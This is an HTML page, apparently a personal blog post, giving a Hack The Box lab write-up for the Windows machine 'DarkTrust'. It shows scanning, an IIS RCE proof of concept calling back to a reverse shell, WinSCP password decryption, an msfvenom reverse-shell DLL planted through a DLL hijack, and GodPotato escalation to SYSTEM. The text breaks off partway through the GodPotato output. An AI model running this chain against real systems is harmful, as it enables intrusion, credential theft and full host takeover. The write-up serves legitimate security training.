@@ -1,0 +1,710 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <meta http-equiv="X-UA-Compatible" content="ie=edge">
+  <title>Hack The Box :: DarkTrust Writeup &mdash; Hackthekat</title>
+  <meta name="description" content="HTB DarkTrust machine writeup by Hackthekat">
+  <link href="https://cdnjs.cloudflare.com/ajax/libs/flag-icon-css/3.5.0/css/flag-icon.min.css" rel="stylesheet" type="text/css">
+  <link rel="stylesheet" href="/main.css">
+  <link rel="icon" type="image/png" href="/favicon.ico">
+  <style>
+    /* ===== HTB WRITEUP PAGE ===== */
+    :root {
+      --htb-green: #9fef00;
+      --htb-green-soft: rgba(159,239,0,0.1);
+      --htb-bg: #0a0e14;
+      --htb-card: #11161d;
+      --htb-card-hover: #161c24;
+      --htb-border: #1f2832;
+      --htb-text: #c9d1d9;
+      --htb-muted: #6b7785;
+      --htb-easy: #9fef00;
+      --htb-medium: #ffaf00;
+      --htb-hard: #ff3838;
+      --htb-insane: #b372ff;
+      --htb-code-bg: #0d1117;
+    }
+
+    *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+    body {
+      background: var(--htb-bg);
+      color: var(--htb-text);
+      font-family: 'Inter', 'Segoe UI', system-ui, -apple-system, sans-serif;
+      font-size: 16px;
+      line-height: 1.7;
+      min-height: 100vh;
+    }
+
+    a { color: var(--htb-green); text-decoration: none; }
+    a:hover { text-decoration: underline; }
+
+    /* ===== TOP NAV ===== */
+    .writeup-nav {
+      position: sticky;
+      top: 0;
+      z-index: 100;
+      background: rgba(10,14,20,0.95);
+      backdrop-filter: blur(10px);
+      border-bottom: 1px solid var(--htb-border);
+      padding: 0.9rem 2rem;
+      display: flex;
+      align-items: center;
+      gap: 1rem;
+    }
+    .writeup-nav .logo {
+      font-family: 'Monaco','Menlo','Courier New',monospace;
+      color: var(--htb-green);
+      font-size: 1.05rem;
+      font-weight: 700;
+      letter-spacing: 1px;
+    }
+    .writeup-nav .logo span { color: #fff; }
+    .nav-sep { color: var(--htb-muted); margin: 0 0.2rem; }
+    .nav-breadcrumb { color: var(--htb-muted); font-size: 0.9rem; }
+    .nav-breadcrumb a { color: var(--htb-muted); }
+    .nav-breadcrumb a:hover { color: var(--htb-green); }
+
+    /* ===== HERO ===== */
+    .writeup-hero {
+      position: relative;
+      background: radial-gradient(ellipse at top, rgba(159,239,0,0.07), transparent 55%),
+                  linear-gradient(180deg, #0a0e14 0%, #0a0e14 100%);
+      padding: 4.5rem 2rem 3.5rem;
+      border-bottom: 1px solid var(--htb-border);
+      overflow: hidden;
+    }
+    .writeup-hero::before {
+      content: '';
+      position: absolute;
+      inset: 0;
+      background-image:
+        linear-gradient(rgba(159,239,0,0.025) 1px, transparent 1px),
+        linear-gradient(90deg, rgba(159,239,0,0.025) 1px, transparent 1px);
+      background-size: 40px 40px;
+      pointer-events: none;
+      mask-image: radial-gradient(ellipse at center, black 30%, transparent 75%);
+      -webkit-mask-image: radial-gradient(ellipse at center, black 30%, transparent 75%);
+    }
+    .writeup-hero-inner {
+      position: relative;
+      z-index: 1;
+      max-width: 860px;
+      margin: 0 auto;
+      text-align: center;
+    }
+    .writeup-hero-prompt {
+      font-family: 'Monaco','Menlo','Courier New',monospace;
+      color: var(--htb-green);
+      font-size: 0.9rem;
+      margin-bottom: 1.2rem;
+      opacity: 0.8;
+    }
+    .writeup-hero-prompt::before { content: '> '; }
+    .writeup-hero h1 {
+      font-size: 3.5rem;
+      font-weight: 700;
+      color: #fff;
+      letter-spacing: -1.5px;
+      line-height: 1.1;
+      margin-bottom: 1.2rem;
+    }
+    .writeup-hero h1 .accent { color: var(--htb-green); }
+    .writeup-badges {
+      display: flex;
+      justify-content: center;
+      gap: 0.6rem;
+      flex-wrap: wrap;
+      margin-bottom: 1.5rem;
+    }
+    .htb-badge {
+      font-size: 0.72rem;
+      padding: 0.25rem 0.75rem;
+      border-radius: 4px;
+      font-weight: 700;
+      text-transform: uppercase;
+      letter-spacing: 0.8px;
+      font-family: 'Monaco','Menlo',monospace;
+    }
+    .os-linux { background: rgba(159,239,0,0.12); color: var(--htb-green); border: 1px solid rgba(159,239,0,0.35); }
+    .os-windows { background: rgba(0,153,255,0.12); color: #0099ff; border: 1px solid rgba(0,153,255,0.35); }
+    .diff-easy { background: rgba(159,239,0,0.12); color: var(--htb-easy); border: 1px solid rgba(159,239,0,0.35); }
+    .diff-medium { background: rgba(255,175,0,0.12); color: var(--htb-medium); border: 1px solid rgba(255,175,0,0.35); }
+    .diff-hard { background: rgba(255,56,56,0.12); color: var(--htb-hard); border: 1px solid rgba(255,56,56,0.35); }
+    .diff-insane { background: rgba(179,114,255,0.12); color: var(--htb-insane); border: 1px solid rgba(179,114,255,0.35); }
+    .writeup-hero-tagline {
+      color: var(--htb-muted);
+      font-size: 0.95rem;
+      font-family: 'Monaco','Menlo',monospace;
+    }
+
+    /* ===== LAYOUT ===== */
+    .writeup-layout {
+      max-width: 860px;
+      margin: 0 auto;
+      padding: 3rem 2rem 5rem;
+    }
+
+    /* ===== MACHINE INFO CARD ===== */
+    .machine-info-card {
+      background: var(--htb-card);
+      border: 1px solid var(--htb-border);
+      border-radius: 8px;
+      padding: 0.5rem 1.5rem;
+      margin-bottom: 2.5rem;
+    }
+    .machine-info-card table { width: 100%; border-collapse: collapse; }
+    .machine-info-card td {
+      padding: 0.7rem 0.5rem;
+      border-bottom: 1px solid var(--htb-border);
+      font-size: 0.9rem;
+    }
+    .machine-info-card tr:last-child td { border-bottom: none; }
+    .machine-info-card td:first-child {
+      color: var(--htb-muted);
+      font-family: 'Monaco','Menlo',monospace;
+      text-transform: uppercase;
+      font-size: 0.78rem;
+      letter-spacing: 0.5px;
+      width: 180px;
+    }
+    .machine-info-card td:last-child { color: #e6edf3; font-weight: 600; }
+
+    /* ===== CONTENT TYPOGRAPHY ===== */
+    .writeup-body p {
+      color: var(--htb-text);
+      margin: 1rem 0;
+      line-height: 1.75;
+    }
+    .writeup-body code {
+      background: var(--htb-green-soft);
+      color: var(--htb-green);
+      padding: 0.1rem 0.4rem;
+      border-radius: 4px;
+      font-family: 'Monaco','Menlo','Courier New',monospace;
+      font-size: 0.85em;
+    }
+    .writeup-body .code-block code { background: none; color: #e6edf3; padding: 0; }
+    .writeup-list { margin: 1rem 0 1rem 1.5rem; }
+    .writeup-list li { margin: 0.4rem 0; }
+    .writeup-body h2.writeup-section-title {
+      font-size: 1.75rem;
+      font-weight: 700;
+      color: #fff;
+      margin: 3rem 0 1rem;
+      padding-bottom: 0.6rem;
+      border-bottom: 1px solid var(--htb-border);
+      letter-spacing: -0.3px;
+    }
+    .writeup-body h2.writeup-section-title::before {
+      content: '# ';
+      color: var(--htb-green);
+      font-family: 'Monaco','Menlo',monospace;
+      font-size: 1.1rem;
+    }
+    .writeup-body h3.writeup-sub-title {
+      font-size: 1.2rem;
+      font-weight: 600;
+      color: #e6edf3;
+      margin: 2rem 0 0.75rem;
+    }
+    .writeup-body h3.writeup-sub-title::before {
+      content: '## ';
+      color: var(--htb-green);
+      font-family: 'Monaco','Menlo',monospace;
+      font-size: 0.85rem;
+      opacity: 0.7;
+    }
+    .writeup-body h4.writeup-step-title {
+      font-size: 1rem;
+      font-weight: 600;
+      color: var(--htb-green);
+      margin: 1.5rem 0 0.5rem;
+      font-family: 'Monaco','Menlo',monospace;
+      letter-spacing: 0.3px;
+    }
+    .writeup-body h4.writeup-step-title::before { content: '\2192 '; opacity: 0.7; }
+
+    /* ===== CODE BLOCKS ===== */
+    .code-block {
+      background: var(--htb-code-bg);
+      border: 1px solid var(--htb-border);
+      border-radius: 8px;
+      margin: 1.2rem 0;
+      overflow: hidden;
+      position: relative;
+    }
+    .code-block::before {
+      content: '';
+      display: block;
+      height: 3px;
+      background: linear-gradient(90deg, var(--htb-green), transparent);
+    }
+    .code-block pre {
+      padding: 1.2rem 1.5rem;
+      overflow-x: auto;
+      margin: 0;
+    }
+    .code-block pre code {
+      font-family: 'Monaco','Menlo','Courier New',monospace;
+      font-size: 0.82rem;
+      color: #e6edf3;
+      line-height: 1.6;
+      white-space: pre;
+    }
+
+    /* ===== TABLE ===== */
+    .table-wrap { overflow-x: auto; margin: 1.5rem 0; }
+    .info-table {
+      width: 100%;
+      border-collapse: collapse;
+      background: var(--htb-card);
+      border: 1px solid var(--htb-border);
+      border-radius: 8px;
+      overflow: hidden;
+      font-size: 0.86rem;
+    }
+    .info-table th {
+      background: rgba(159,239,0,0.06);
+      color: var(--htb-green);
+      text-align: left;
+      padding: 0.75rem 1rem;
+      font-family: 'Monaco','Menlo',monospace;
+      font-size: 0.78rem;
+      text-transform: uppercase;
+      letter-spacing: 0.5px;
+      border-bottom: 1px solid var(--htb-border);
+    }
+    .info-table td {
+      padding: 0.75rem 1rem;
+      border-bottom: 1px solid var(--htb-border);
+      vertical-align: top;
+      color: var(--htb-text);
+    }
+    .info-table tr:last-child td { border-bottom: none; }
+
+    /* ===== SCREENSHOTS ===== */
+    .screenshot-wrap {
+      margin: 1.5rem 0;
+      background: var(--htb-card);
+      border: 1px solid var(--htb-border);
+      border-radius: 8px;
+      overflow: hidden;
+    }
+    .screenshot-wrap img {
+      width: 100%;
+      height: auto;
+      display: block;
+    }
+    .img-caption {
+      display: block;
+      padding: 0.5rem 1rem;
+      font-size: 0.8rem;
+      color: var(--htb-muted);
+      font-style: italic;
+      border-top: 1px solid var(--htb-border);
+    }
+
+    /* ===== FLAG BOXES ===== */
+    .flag-box {
+      background: rgba(159,239,0,0.06);
+      border: 1px solid rgba(159,239,0,0.3);
+      border-left: 4px solid var(--htb-green);
+      border-radius: 8px;
+      padding: 1rem 1.5rem;
+      margin: 1.5rem 0;
+      display: flex;
+      align-items: center;
+      gap: 1rem;
+      flex-wrap: wrap;
+    }
+    .flag-box .flag-label {
+      color: var(--htb-green);
+      font-family: 'Monaco','Menlo',monospace;
+      font-weight: 700;
+      text-transform: uppercase;
+      font-size: 0.8rem;
+      letter-spacing: 0.8px;
+    }
+    .flag-box .flag-value {
+      color: #e6edf3;
+      font-family: 'Monaco','Menlo','Courier New',monospace;
+      font-size: 0.95rem;
+      word-break: break-all;
+    }
+
+    /* ===== ROOTED BOX ===== */
+    .rooted-box {
+      background: linear-gradient(90deg, rgba(159,239,0,0.12), rgba(159,239,0,0.02));
+      border: 1px solid rgba(159,239,0,0.4);
+      border-radius: 8px;
+      padding: 1.1rem 1.5rem;
+      margin: 2.5rem 0 1.5rem;
+      text-align: center;
+      color: var(--htb-green);
+      font-family: 'Monaco','Menlo',monospace;
+      font-weight: 700;
+      font-size: 1.1rem;
+      letter-spacing: 0.5px;
+    }
+
+    /* ===== FOOTER ===== */
+    .writeup-footer {
+      border-top: 1px solid var(--htb-border);
+      padding: 2rem;
+      text-align: center;
+      color: var(--htb-muted);
+      font-size: 0.85rem;
+      font-family: 'Monaco','Menlo',monospace;
+    }
+
+    @media (max-width: 600px) {
+      .writeup-hero h1 { font-size: 2.3rem; }
+      .machine-info-card td:first-child { width: auto; }
+    }
+  </style>
+</head>
+<body>
+  <nav class="writeup-nav">
+    <span class="logo">kat<span>security</span></span>
+    <span class="nav-breadcrumb">
+      <a href="/">home</a><span class="nav-sep">/</span><a href="/writeups">writeups</a><span class="nav-sep">/</span>darktrust
+    </span>
+  </nav>
+
+  <header class="writeup-hero">
+    <div class="writeup-hero-inner">
+      <div class="writeup-hero-prompt">cat Writeup DarkTrust.md</div>
+      <h1>Hack The Box: <span class="accent">DarkTrust</span></h1>
+      <div class="writeup-badges">
+        <span class="htb-badge os-windows">Windows</span>
+        <span class="htb-badge diff-medium">Medium</span>
+      </div>
+      <div class="writeup-hero-tagline">IIS NemesIIS RCE &rarr; WinSCP creds &rarr; DLL hijack &rarr; SeImpersonate &rarr; SYSTEM</div>
+    </div>
+  </header>
+
+  <main class="writeup-layout">
+    <div class="machine-info-card">
+      <table>
+        <tr><td>Machine</td><td>DarkTrust</td></tr>
+        <tr><td>Difficulty</td><td>Medium</td></tr>
+        <tr><td>OS</td><td>Windows</td></tr>
+      </table>
+    </div>
+
+    <article class="writeup-body">
+        <h2 class="writeup-section-title">Machine Overview</h2>
+        <p>DarkTrust is a Windows machine on Hack The Box. It exposes only HTTPS and RDP, with IIS 10.0 serving the <code>DarkTrust Advisory</code> site. The foothold comes from <code>CVE-2026-142748</code> (NemesIIS), an ASP.NET remote code execution flaw that lands a shell as the low-privileged <code>svc_web</code> account. From there, a saved <code>WinSCP.ini</code> profile yields the stored credentials of the <code>sarah</code> domain user after decrypting the proprietary WinSCP password format, which opens an RDP session. The privilege escalation chains two techniques: <code>CVE-2026-88235</code> (DAEDALUS-CBS), a COM-based TrustedInstaller DLL hijack that pivots the interactive RDP session to <code>NT AUTHORITY\NETWORK SERVICE</code>, and finally <code>GodPotato</code>, which abuses <code>SeImpersonatePrivilege</code> to impersonate the SYSTEM token and read the root flag.</p>
+        <h2 class="writeup-section-title">Initial Enumeration</h2>
+        <h3 class="writeup-sub-title">Port Scanning</h3>
+        <p>I start with a full TCP port scan to find every open port on the machine.</p>
+        <div class="code-block"><pre><code>┌─[eu-dedivip-4]─[10.10.14.158]─[hackthekat123@htb-0c4y8ngzgc]─[~]
+└──╼ [★]$ nmap 10.129.2.39
+Starting Nmap 7.95 ( https://nmap.org ) at 2026-12-13 13:34 EST
+Nmap scan report for 10.129.2.39
+Host is up (0.0074s latency).
+Not shown: 998 filtered tcp ports (no-response)
+PORT     STATE SERVICE
+443/tcp  open  https
+3389/tcp open  ms-wbt-server</code></pre></div>
+        <p>Only two ports are open: HTTPS and RDP. I run a scripted version scan against both to fingerprint the services.</p>
+        <div class="code-block"><pre><code>┌─[eu-dedivip-4]─[10.10.14.158]─[hackthekat123@htb-0c4y8ngzgc]─[~]
+└──╼ [★]$ nmap -p443,3389 -sCV 10.129.2.39
+Starting Nmap 7.95 ( https://nmap.org ) at 2026-12-13 13:36 EST
+Nmap scan report for 10.129.2.39
+Host is up (0.0074s latency).
+
+PORT     STATE SERVICE       VERSION
+443/tcp  open  ssl/http      Microsoft IIS httpd 10.0
+|_http-server-header: Microsoft-IIS/10.0
+|_ssl-date: TLS randomness does not represent time
+| http-methods: 
+|_  Potentially risky methods: TRACE
+| tls-alpn: 
+|_  http/1.1
+|_http-title: DarkTrust Advisory
+| ssl-cert: Subject: commonName=DarkTrust
+| Subject Alternative Name: DNS:DarkTrust
+| Not valid before: 2026-12-10T05:40:49
+|_Not valid after:  2126-12-10T05:50:44
+3389/tcp open  ms-wbt-server Microsoft Terminal Services
+|_ssl-date: TLS randomness does not represent time
+| ssl-cert: Subject: commonName=DarkTrust
+| Not valid before: 2026-12-08T15:20:03
+|_Not valid after:  2027-06-09T15:20:03
+| rdp-ntlm-info: 
+|   Target_Name: DARKTRUST
+|   NetBIOS_Domain_Name: DARKTRUST
+|   NetBIOS_Computer_Name: DARKTRUST
+|   DNS_Domain_Name: DarkTrust
+|   DNS_Computer_Name: DarkTrust
+|   Product_Version: 10.0.26100
+|_  System_Time: 2026-12-13T18:37:12+00:00
+Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows</code></pre></div>
+        <p>The scan confirms <strong>IIS 10.0</strong> on port 443 serving a page titled *DarkTrust Advisory*, and <strong>Microsoft Terminal Services (RDP)</strong> on port 3389. The RDP NTLM info leaks the host and domain name <code>DARKTRUST</code>.</p>
+        <h3 class="writeup-sub-title">Web Enumeration</h3>
+        <p>I browse to the HTTPS site, but the landing page contains nothing of interest. To find hidden content, I fuzz for directories with <code>ffuf</code>.</p>
+        <div class="code-block"><pre><code>┌─[eu-dedivip-4]─[10.10.14.158]─[hackthekat123@htb-0c4y8ngzgc]─[~]
+└──╼ [★]$ ffuf -u https://darktrust.htb/FUZZ -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -ac
+
+aspnet_client           [Status: 301, Size: 159, Words: 9, Lines: 2, Duration: 28ms]
+
+┌─[eu-dedivip-4]─[10.10.14.158]─[hackthekat123@htb-0c4y8ngzgc]─[~]
+└──╼ [★]$ ffuf -u https://darktrust.htb/aspnet_client/FUZZ -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -ac
+
+system_web              [Status: 301, Size: 170, Words: 9, Lines: 2, Duration: 19ms]</code></pre></div>
+        <p>The fuzzing only surfaces the standard ASP.NET <code>aspnet_client/system_web</code> directories, neither of which is browsable or useful. With no obvious web content to attack, I shift focus to the IIS server itself and look for a known vulnerability affecting this version.</p>
+        <h2 class="writeup-section-title">Foothold: NemesIIS Remote Code Execution (CVE-2026-142748)</h2>
+        <h3 class="writeup-sub-title">IIS 10.0 Vulnerability Analysis</h3>
+        <p>Microsoft IIS 10.0 has 29 known vulnerabilities: 3 critical, 7 high, 18 medium, and 1 low. Five are reported as exploited in the wild. Whether a given server is affected depends on its Windows version, installed updates, and configuration. The most relevant recent flaws are summarised below.</p>
+        <div class="table-wrap"><table class="info-table">
+          <thead><tr><th>Vulnerability</th><th>What it can do</th><th>Update Status</th></tr></thead>
+          <tbody>
+            <tr><td>CVE-2026-142748 (NemesIIS)</td><td>Remote code execution through ASP.NET on .NET Framework</td><td>Microsoft released a .NET Framework security update on December 8, 2026. Active exploitation has been reported.</td></tr>
+            <tr><td>CVE-2026-105519</td><td>Bypass some IIS application access restrictions; in some configurations, this may lead to remote code execution</td><td>An out-of-band IIS update was released December 10, 2026. Microsoft reports active exploitation.</td></tr>
+            <tr><td>CVE-2026-145705 (iis2bleed)</td><td>HTTP.sys information disclosure that can expose cached file contents, potentially including web.config</td><td>The issue affects certain HTTP/2 or HTTP/3 configurations.</td></tr>
+          </tbody></table></div>
+        <p>The NemesIIS flaw, <strong>CVE-2026-142748</strong>, stands out: it is an ASP.NET remote code execution vulnerability on the .NET Framework, with active exploitation reported in the wild. Given that DarkTrust is running an unpatched IIS 10.0 application, this is the most promising path to a foothold.</p>
+        <h3 class="writeup-sub-title">Exploitation</h3>
+        <p>I use the public proof-of-concept at <a href="https://github.com/cleverg0d/NemesIIS-CVE-2026-142748" target="_blank" rel="noopener">cleverg0d/NemesIIS-CVE-2026-142748</a> to exploit the flaw. The script confirms the target is vulnerable and sends a payload that calls back to a reverse shell listener on my machine.</p>
+        <div class="code-block"><pre><code>┌─[eu-dedivip-4]─[10.10.14.158]─[hackthekat123@htb-0c4y8ngzgc]─[~/NemesIIS-CVE-2026-142748]
+└──╼ [★]$ python3 nemesiis_exec.py --target https://10.129.2.39 --reverse 10.10.14.158:4444
+[*] TLS verification disabled (use --verify to enforce)
+[+] VULNERABLE  host=DARKTRUST
+[*] winsxs=x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15912.0_none_f151494915932ca3  base=/
+[*] spawn: HTTP/1.1 500 Internal Server Error - the payload is detached, waiting for the callback</code></pre></div>
+        <p>I keep a <code>netcat</code> listener open on port 4444 to catch the incoming shell.</p>
+        <div class="code-block"><pre><code>┌─[eu-dedivip-4]─[10.10.14.158]─[hackthekat123@htb-0c4y8ngzgc]─[~]
+└──╼ [★]$ nc -lvnp 4444
+Listening on 0.0.0.0 4444
+Connection received on 10.129.2.39 56593
+PS&gt;</code></pre></div>
+        <p>The callback lands and I get a PowerShell session as the <code>svc_web</code> service account, which is enough to read the user flag.</p>
+        <div class="flag-box">
+          <span class="flag-label">User Flag</span>
+          <span class="flag-value">d9ec58d29db6944696e7403057394664</span>
+        </div>
+        <h2 class="writeup-section-title">Lateral Movement: WinSCP Credential Recovery</h2>
+        <p>With a shell as <code>svc_web</code>, I enumerate the filesystem for sensitive files and find a WinSCP installation under <code>C:\Program Files\WinSCP</code>. Its <code>WinSCP.ini</code> configuration file stores a saved session for the <code>sarah</code> user, including her password in WinSCP's encrypted format.</p>
+        <div class="code-block"><pre><code>PS&gt; type WinSCP.ini
+[Configuration]
+JumpList=sarah@dc.darktrust.htb
+
+[Sessions\sarah@dc.darktrust.htb]
+HostName=dc.darktrust.htb
+UserName=sarah
+Password=A35C7F5C2F3D2E3D34383F72383D2E37282E292F287234283E3914061B25313F10370D32126B7DE3D1E8D8816AF182FABE53</code></pre></div>
+        <h3 class="writeup-sub-title">Decrypting the WinSCP Password</h3>
+        <p>WinSCP does not hash stored passwords — it obfuscates them with a simple, reversible XOR-based scheme keyed on the hostname and username. I use a short Python script that reproduces the WinSCP decryption algorithm to recover the plaintext.</p>
+        <div class="code-block"><pre><code>┌─[eu-dedivip-4]─[10.10.14.158]─[hackthekat123@htb-ccad6kl94p]─[~/winscppasswd]
+└──╼ [★]$ python3 &lt;&lt; 'EOF'
+def decrypt_winscp(hostname, username, password):
+    MAGIC = 0xA3
+    MAGIC2 = 0xFF
+
+    password = password.upper()
+    flag = int(password[:2], 16)
+    if flag == MAGIC2:
+        password = password[4:]
+    
+    result = ""
+    for i in range(0, len(password), 2):
+        a = int(password[i:i+2], 16)
+        result += chr(255 &amp; ~(a ^ MAGIC))
+    
+    if flag == MAGIC2:
+        length = int(result[:2])
+        result = result[2:]
+        result = result[int(result[:2])+2:]
+    else:
+        length = flag
+        result = result[len(hostname)+len(username):]
+    
+    return result[:length]
+
+print(decrypt_winscp("dc.darktrust.htb", "sarah", "A35C7F5C2F3D2E3D34383F72383D2E37282E292F287234283E3914061B25313F10370D32126B7DE3D1E8D8816AF182FABE53"))
+EOF
+.htbeHZGymcLkQnN7!</code></pre></div>
+        <p>The script recovers <code>sarah</code>'s credentials:</p>
+        <ul class="writeup-list">
+          <li><strong>Username:</strong> <code>sarah</code></li>
+          <li><strong>Password:</strong> <code>eHZGymcLkQnN7!</code></li>
+        </ul>
+        <h3 class="writeup-sub-title">RDP as sarah</h3>
+        <p>With valid credentials in hand, I log in over RDP using <code>xfreerdp</code>. An interactive desktop session will matter for the privilege escalation step that follows.</p>
+        <div class="code-block"><pre><code>┌─[eu-dedivip-4]─[10.10.14.158]─[hackthekat123@htb-ccad6kl94p]─[~]
+└──╼ [★]$ xfreerdp /u:sarah /p:'eHZGymcLkQnN7!' /v:dc.darktrust.htb</code></pre></div>
+        <p>Once on the machine, I check the privileges and group memberships of the <code>sarah</code> account.</p>
+        <div class="code-block"><pre><code>PS C:\Users\sarah\Documents&gt; whoami /all
+
+USER INFORMATION
+----------------
+
+User Name       SID
+=============== =============================================
+darktrust\sarah S-1-5-21-1152179935-589108180-1989892463-1001
+
+
+GROUP INFORMATION
+-----------------
+
+Group Name                             Type             SID          Attributes
+====================================== ================ ============ ==================================================
+Everyone                               Well-known group S-1-1-0      Mandatory group, Enabled by default, Enabled group
+BUILTIN\Remote Desktop Users           Alias            S-1-5-32-555 Mandatory group, Enabled by default, Enabled group
+BUILTIN\Users                          Alias            S-1-5-32-545 Mandatory group, Enabled by default, Enabled group
+NT AUTHORITY\REMOTE INTERACTIVE LOGON  Well-known group S-1-5-14     Mandatory group, Enabled by default, Enabled group
+NT AUTHORITY\INTERACTIVE               Well-known group S-1-5-4      Mandatory group, Enabled by default, Enabled group
+NT AUTHORITY\Authenticated Users       Well-known group S-1-5-11     Mandatory group, Enabled by default, Enabled group
+NT AUTHORITY\This Organization         Well-known group S-1-5-15     Mandatory group, Enabled by default, Enabled group
+NT AUTHORITY\Local account             Well-known group S-1-5-113    Mandatory group, Enabled by default, Enabled group
+LOCAL                                  Well-known group S-1-2-0      Mandatory group, Enabled by default, Enabled group
+NT AUTHORITY\NTLM Authentication       Well-known group S-1-5-64-10  Mandatory group, Enabled by default, Enabled group
+Mandatory Label\Medium Mandatory Level Label            S-1-16-8192
+
+
+PRIVILEGES INFORMATION
+----------------------
+
+Privilege Name                Description                    State
+============================= ============================== ========
+SeChangeNotifyPrivilege       Bypass traverse checking       Enabled
+SeIncreaseWorkingSetPrivilege Increase a process working set Disabled
+
+PS C:\Users\sarah\Documents&gt;</code></pre></div>
+        <p>The <code>sarah</code> account holds no exploitable privileges of its own. What matters here is the logon type: unlike the <code>svc_web</code> IIS service logon, this RDP desktop session carries both the <code>INTERACTIVE</code> and <code>REMOTE INTERACTIVE LOGON</code> group SIDs. That satisfies the COM activation precondition for the next vulnerability.</p>
+        <h2 class="writeup-section-title">Privilege Escalation: DLL Hijack &amp; SeImpersonate</h2>
+        <h3 class="writeup-sub-title">COM DLL Hijack via DAEDALUS-CBS (CVE-2026-88235)</h3>
+        <p><strong>CVE-2026-88235</strong> (DAEDALUS-CBS) abuses a COM-based TrustedInstaller primitive that an interactive, low-privilege caller can reach to perform privileged file operations. I transfer the PoC from <a href="https://github.com/araizcorp/CVE-2026-88235-DAEDALUS-CBS" target="_blank" rel="noopener">araizcorp/CVE-2026-88235-DAEDALUS-CBS</a> to the machine and run its <code>check</code> mode to confirm the session is vulnerable.</p>
+        <div class="code-block"><pre><code>Invoke-WebRequest -Uri http://10.10.14.158:8888/daedalus_cbs.exe -OutFile C:\Users\sarah\Documents\daedalus_cbs.exe
+
+PS C:\Users\sarah\Documents&gt; .\daedalus_cbs.exe check
+
+CVE-2026-88235 | TRUSTEDINSTALLER PRIMITIVE
+
+  INTERACTIVE token:                         yes
+  CoInitializeEx                               0x00000000
+  CoInitializeSecurity                         0x00000000
+  CoCreateInstance(ICbsSession9)               0x00000000
+  ICbsSession9::Initialize                     0x00000000
+  CreateExternalTransformerExecutor            0x00000000
+  [VULNERABLE] Low-privilege INTERACTIVE caller obtained the privileged executor.</code></pre></div>
+        <p>The check succeeds, so I can use the primitive to write an arbitrary file into a protected system path. The plan is a classic DLL hijack: drop a malicious <code>tzres.dll</code> into <code>C:\Windows\System32\wbem\</code>, where it will be loaded by a privileged process. First I build the payload DLL with <code>msfvenom</code>, pointing a reverse shell back to my listener.</p>
+        <div class="code-block"><pre><code>msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.10.14.158 LPORT=4444 -f dll -o tzres.dll</code></pre></div>
+        <p>Then I use the DAEDALUS-CBS executor to copy the malicious DLL into the protected <code>wbem</code> directory.</p>
+        <div class="code-block"><pre><code>PS C:\Users\Public&gt; .\daedalus_cbs.exe copy --src C:\Users\sarah\Documents\tzres.dll --dst C:\Windows\System32\wbem\tzres.dll
+
+CVE-2026-88235 | TRUSTEDINSTALLER PRIMITIVE
+
+  operation:   copy
+  type:        File
+  src:         C:\Users\sarah\Documents\tzres.dll
+  dst:         C:\Windows\System32\wbem
+  name:        tzres.dll
+  run-root:    C:\Users\Public\poc-4436-6192171
+  file-storage: C:\Users\Public\poc-4436-6192171\pseudo
+  manifest:    C:\Users\Public\poc-4436-6192171\manifest.xml
+  template:    C:\Users\Default\NTUSER.DAT (65536 bytes)
+  ref-image:   C:\Users\Public\poc-4436-6192171\poc-ref
+  CoInitializeEx                               0x00000000
+  CoInitializeSecurity                         0x00000000
+  CoCreateInstance(ICbsSession9)               0x00000000
+  ICbsSession9::Initialize                     0x00000000
+  CreateExternalTransformerExecutor            0x00000000
+  Executor::Initialize                         0x00000000
+  Executor::Install                            0x00000000
+  Executor::Commit                             0x00000000
+  [*] COPY DATA SUCCESS
+  target-exists: yes</code></pre></div>
+        <p>The copy succeeds. The <code>wbem</code> directory is used by WMI, so running <code>systeminfo</code> triggers a WMI query that loads the hijacked <code>tzres.dll</code>. With my listener ready, that fires the reverse shell as <code>NT AUTHORITY\NETWORK SERVICE</code>.</p>
+        <div class="code-block"><pre><code>┌─[eu-dedivip-4]─[10.10.14.158]─[hackthekat123@htb-ccad6kl94p]─[~/CVE-2026-88235-DAEDALUS-CBS/build]
+└──╼ [★]$ nc -lvnp 4444
+Listening on 0.0.0.0 4444
+Connection received on 10.129.2.116 55598
+
+C:\Windows\System32&gt;whoami
+whoami
+nt authority\network service</code></pre></div>
+        <h3 class="writeup-sub-title">GodPotato: SeImpersonate to SYSTEM</h3>
+        <p>I check what the <code>NETWORK SERVICE</code> account can do.</p>
+        <div class="code-block"><pre><code>C:\Windows\System32&gt;whoami /all
+whoami /all
+
+User Name                    SID     
+============================ ========
+nt authority\network service S-1-5-20
+
+PRIVILEGES INFORMATION
+----------------------
+
+Privilege Name                Description                               State   
+============================= ========================================= ========
+SeAssignPrimaryTokenPrivilege Replace a process level token             Disabled
+SeIncreaseQuotaPrivilege      Adjust memory quotas for a process        Disabled
+SeAuditPrivilege              Generate security audits                  Disabled
+SeChangeNotifyPrivilege       Bypass traverse checking                  Enabled 
+SeImpersonatePrivilege        Impersonate a client after authentication Enabled 
+SeCreateGlobalPrivilege       Create global objects                     Enabled 
+SeIncreaseWorkingSetPrivilege Increase a process working set            Disabled</code></pre></div>
+        <p>The account holds <code>SeImpersonatePrivilege</code>, which is the key to a full SYSTEM takeover. I use <code>GodPotato</code>, which abuses this privilege by coercing a SYSTEM-level DCOM authentication into a named pipe it controls, then impersonates the resulting SYSTEM token to run a command of my choice — here, reading the root flag directly.</p>
+        <div class="code-block"><pre><code>C:\Users\Public&gt;.\GodPotato.exe -cmd "cmd /c type C:\Users\Administrator\Desktop\root.txt"
+.\GodPotato.exe -cmd "cmd /c type C:\Users\Administrator\Desktop\root.txt"
+[*] CombaseModule: 0x140707577987072
+[*] DispatchTable: 0x140707580720720
+[*] UseProtseqFunction: 0x140707579692720
+[*] UseProtseqFunctionParamCount: 6
+[*] HookRPC
+[*] Start PipeServer
+[*] Trigger RPCSS
+[*] CreateNamedPipe \\.\pipe\24401cae-9fd9-4612-a3d5-8172d9ab59fe\pipe\epmapper
+[*] DCOM obj GUID: 00000000-0000-0000-c000-000000000046
+[*] DCOM obj IPID: 0000e402-11ec-ffff-55cb-4ad3eddcd795
+[*] DCOM obj OXID: 0xf85adb3d0b53bdca
+[*] DCOM obj OID: 0xc3a952046b04cd64
+[*] DCOM obj Flags: 0x281
+[*] DCOM obj PublicRefs: 0x0
